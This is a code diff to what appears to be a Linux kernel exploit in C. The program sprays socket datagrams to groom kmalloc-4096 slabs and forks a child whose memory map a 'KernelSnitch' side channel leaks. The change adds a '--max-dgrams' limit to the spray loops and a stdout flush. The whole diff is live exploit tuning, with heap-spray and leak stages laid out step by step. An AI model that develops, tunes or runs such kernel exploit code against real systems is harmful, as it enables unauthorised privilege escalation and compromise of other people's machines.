@@ -51,6 +51,7 @@ static int g_spray_socks = 64;
 static int g_do_probe = 0;
 static int g_do_spray = 1;
 static int g_parent_cpu = 3;
+static int g_max_dgrams = 1536;
 
 static int g_bv[RC_MAX_SOCKS][2]; /* burst: exactly 1 dgram each */
 static int g_sv[RC_MAX_SOCKS][2]; /* spray: many dgrams each */
@@ -100,6 +101,7 @@ int main(int argc, char **argv) {
         else if (!strcmp(argv[i], "--brute-threads") && i + 1 < argc) g_brute_threads = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--leak-cpu") && i + 1 < argc) g_cpu = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--parent-cpu") && i + 1 < argc) g_parent_cpu = atoi(argv[++i]);
+        else if (!strcmp(argv[i], "--max-dgrams") && i + 1 < argc) g_max_dgrams = atoi(argv[++i]);
         else {
             printf("usage: %s [--pre-slabs N] [--post-slabs N] [--burst-socks N]"
                    " [--spray-socks N] [--probe] [--no-spray] [--threads N]"
@@ -140,6 +142,7 @@ int main(int argc, char **argv) {
         pids[npids++] = p;
     }
     printf("[rc] pre sleepers=%d t=%llums\n", npids, (unsigned long long)(now_ms() - t0));
+    fflush(stdout);
 
     /* ---- 2. leak child: its own mm is what KernelSnitch leaks --------- */
     pid_t leak = fork();
@@ -215,12 +218,13 @@ int main(int argc, char **argv) {
     /* ---- 7. spray 3776B dgrams -> kmalloc-4096 order-3 slabs ---------- */
     if (g_do_spray) {
         uint64_t ts = now_ms();
-        for (int i = 0; i < g_burst_socks; i++) {
+        if (g_max_dgrams < 1) g_max_dgrams = 1;
+        for (int i = 0; i < g_burst_socks && g_burst_sent < g_max_dgrams; i++) {
             if (send(g_bv[i][0], payload, SPRAY_LEN, MSG_DONTWAIT) == (ssize_t)SPRAY_LEN)
                 g_burst_sent++;
         }
-        for (int i = 0; i < g_spray_socks; i++) {
-            for (int k = 0; k < 4096; k++) {
+        for (int i = 0; i < g_spray_socks && g_burst_sent + g_spray_sent < g_max_dgrams; i++) {
+            for (int k = 0; k < 4096 && g_burst_sent + g_spray_sent < g_max_dgrams; k++) {
                 if (send(g_sv[i][0], payload, SPRAY_LEN, MSG_DONTWAIT) != (ssize_t)SPRAY_LEN)
                     break;
                 g_spray_sent++;
